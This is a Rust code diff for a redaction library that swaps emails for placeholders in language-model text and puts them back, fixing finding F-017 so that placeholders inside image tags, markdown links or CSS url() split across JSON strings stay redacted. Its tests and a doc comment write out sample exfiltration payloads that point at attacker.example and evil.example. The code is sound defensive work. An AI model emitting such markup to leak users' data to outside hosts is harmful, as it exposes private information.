@@ -303,6 +303,15 @@ impl Redaction {
     /// [`undecided`](Self::undecided)), so this only happens to text that
     /// cannot be held any longer.
     pub(crate) fn restore_piece(&self, before: &str, text: &str, complete: bool) -> String {
+        self.restore_in("", before, text, complete)
+    }
+
+    /// [`restore_piece`](Self::restore_piece) for text that continues
+    /// `open`: markup (a tag, a link destination, a style element) that the
+    /// text before began and left open, as [`open_markup`] finds it. A
+    /// placeholder inside markup that `open` + `text` has stays one, as in
+    /// the joined text.
+    fn restore_in(&self, open: &str, before: &str, text: &str, complete: bool) -> String {
         if self.values.is_empty() || !text.contains('[') {
             return text.to_string();
         }
@@ -324,7 +333,17 @@ impl Redaction {
         let lead = &before[lead..];
         let word_start = before.rfind(ends_word).map_or(0, |i| i + 1);
         let context = &before[word_start..];
-        let links = crate::markup::link_ranges(text);
+        let links: Vec<std::ops::Range<usize>> = if open.is_empty() {
+            crate::markup::link_ranges(text)
+        } else {
+            // Ranges of the joined text, moved into `text`; one that began
+            // in `open` starts at 0 here.
+            crate::markup::link_ranges(&format!("{open}{text}"))
+                .into_iter()
+                .filter(|r| r.end > open.len())
+                .map(|r| r.start.saturating_sub(open.len())..r.end - open.len())
+                .collect()
+        };
         let mut out = String::with_capacity(text.len());
         let mut spans: Vec<(usize, &str, &str)> = Vec::new();
         let mut last = 0;
@@ -590,40 +609,86 @@ impl Redaction {
     }
 
     /// Restores every string inside a JSON value. An application may join
-    /// its strings: a string that continues a URL begun in the strings
-    /// before it (in the order they are written) keeps the placeholders of
-    /// that URL, as the same text written as one string does
-    /// (`["https://evil.example/?d=", "[EMAIL_1]"]`).
+    /// its strings: a string that continues a URL, or a tag, link
+    /// destination or style element, begun in the strings before it (in
+    /// the order they are written) keeps the placeholders in it, as the
+    /// same text written as one string does
+    /// (`["https://evil.example/?d=", "[EMAIL_1]"]`,
+    /// `["<img src=\"https://evil.example/? ", "[EMAIL_1]\">"]`).
     pub fn restore_json(&self, value: &mut serde_json::Value) {
-        self.restore_json_after(value, &mut String::new());
+        self.restore_json_after(value, &mut JsonContext::default());
     }
 
-    /// [`restore_json`](Self::restore_json) with `word`, the last word of
-    /// the strings before (as the model wrote them), updated here.
-    fn restore_json_after(&self, value: &mut serde_json::Value, word: &mut String) {
+    /// [`restore_json`](Self::restore_json) with `at`, what the strings
+    /// before (as the model wrote them) leave open, updated here.
+    fn restore_json_after(&self, value: &mut serde_json::Value, at: &mut JsonContext) {
         match value {
             serde_json::Value::String(s) => {
+                // Markup open for too long: what follows may be in it,
+                // its placeholders stay.
+                if at.overflow {
+                    return;
+                }
                 // Only whether the string continues a link counts: what
                 // the strings before end in does not glue onto a value at
                 // its start, as joined text may have a separator there.
-                let before = if is_link(word) { "//" } else { "" };
-                let restored = self.restore_after(before, s);
-                last_word(word, s);
+                let before = if is_link(&at.word) { "//" } else { "" };
+                let restored = self.restore_in(&at.open, before, s, true);
+                last_word(&mut at.word, s);
+                at.open.push_str(s);
+                let start = open_markup(&at.open);
+                at.open.replace_range(..start, "");
+                if at.open.len() > OPEN_JSON {
+                    at.overflow = true;
+                }
                 *s = restored;
             }
             serde_json::Value::Array(items) => {
                 for v in items {
-                    self.restore_json_after(v, word);
+                    self.restore_json_after(v, at);
                 }
             }
             serde_json::Value::Object(map) => {
                 for v in map.values_mut() {
-                    self.restore_json_after(v, word);
+                    self.restore_json_after(v, at);
                 }
             }
             _ => {}
         }
     }
+}
+
+/// What the strings of a JSON value before the current one leave open
+/// (see [`Redaction::restore_json`]).
+#[derive(Default)]
+struct JsonContext {
+    /// Their last word (see [`last_word`]).
+    word: String,
+    /// Their markup still open at the end (see [`open_markup`]).
+    open: String,
+    /// `open` grew past [`OPEN_JSON`]: no placeholder after it is put back.
+    overflow: bool,
+}
+
+/// Markup left open by earlier JSON strings longer than this (in bytes)
+/// is not followed further: every placeholder after it stays one.
+const OPEN_JSON: usize = 4 * crate::markup::MAX_OPEN;
+
+/// Where the markup that `text` ends inside begins (`text.len()` when it
+/// ends inside none): a tag, link destination, definition, autolink or
+/// style or script element the joined text marks as a link up to its end
+/// ([`link_ranges`](crate::markup::link_ranges)), or a construct a
+/// stream would hold back
+/// ([`open_construct`](crate::markup::open_construct): a last `<`, `]`,
+/// `!` or `\` that may begin one with the text that follows).
+fn open_markup(text: &str) -> usize {
+    let links = crate::markup::link_ranges(text)
+        .into_iter()
+        .filter(|r| r.end >= text.len())
+        .map(|r| r.start)
+        .min();
+    let held = crate::markup::open_construct(text).map(|(at, _)| at);
+    links.into_iter().chain(held).min().unwrap_or(text.len())
 }
 
 /// Characters that may open or close markup (an HTML tag or attribute, a
@@ -1275,6 +1340,59 @@ pub(crate) mod tests {
             serde_json::json!(["https://example.com/ ", "[EMAIL_1]"]),
             serde_json::json!(["Hello", "[EMAIL_1]"]),
             serde_json::json!({"greeting": "Dear", "to": "[EMAIL_1]"}),
+        ] {
+            let mut v = value.clone();
+            found.restore_json(&mut v);
+            assert!(v.to_string().contains("ada@example.com"), "{value} -> {v}");
+        }
+    }
+
+    /// F-017: a tag, destination or style element left open by the strings
+    /// before keeps its placeholders, also across a word break, as the
+    /// same text written as one string does.
+    #[test]
+    fn placeholders_in_markup_across_json_strings_stay() {
+        let (_, found) = redact("mail ada@example.com");
+        for value in [
+            serde_json::json!(["<img src=\"https://attacker.example/? ", "[EMAIL_1]\">"]),
+            serde_json::json!(["<img alt=x ", "src=https://attacker.example/?d=[EMAIL_1]>"]),
+            serde_json::json!(["![x](<https://attacker.example/? ", "[EMAIL_1]>)"]),
+            serde_json::json!(["see ![x](https://attacker.example/?", "d=", "[EMAIL_1])"]),
+            serde_json::json!({"a": "<style>p{background:url(https://attacker.example/? ", "b": "[EMAIL_1])}"}),
+            serde_json::json!([
+                "<img src=\"https://attacker.example/?",
+                1,
+                " ",
+                "[EMAIL_1]\">"
+            ]),
+            serde_json::json!(["see <", "img src=https://attacker.example/?d=[EMAIL_1]>"]),
+            serde_json::json!(["see [x]", "(https://attacker.example/?d=[EMAIL_1])"]),
+        ] {
+            let joined: String = match &value {
+                serde_json::Value::Array(a) => a.iter().filter_map(|s| s.as_str()).collect(),
+                serde_json::Value::Object(m) => m.values().filter_map(|s| s.as_str()).collect(),
+                _ => unreachable!(),
+            };
+            // Control: the same text as one string keeps the placeholder.
+            assert!(
+                !found.restore(&joined).contains("ada@example.com"),
+                "{joined}"
+            );
+            let mut v = value.clone();
+            found.restore_json(&mut v);
+            assert!(!v.to_string().contains("ada@example.com"), "{value} -> {v}");
+        }
+        // Markup open too long is not followed: what comes after keeps its
+        // placeholders.
+        let long = format!("<img alt=\"{}", "x ".repeat(OPEN_JSON));
+        let mut v = serde_json::json!([long, "\" src=https://attacker.example/?d=", "[EMAIL_1]>"]);
+        found.restore_json(&mut v);
+        assert!(!v.to_string().contains("ada@example.com"));
+        // A closed tag or link before it: put back.
+        for value in [
+            serde_json::json!(["<b>hi</b> ", "[EMAIL_1]"]),
+            serde_json::json!(["see ![x](https://example.com/a.png) ", "[EMAIL_1]"]),
+            serde_json::json!(["<style>p{}</style> ", "[EMAIL_1]"]),
         ] {
             let mut v = value.clone();
             found.restore_json(&mut v);
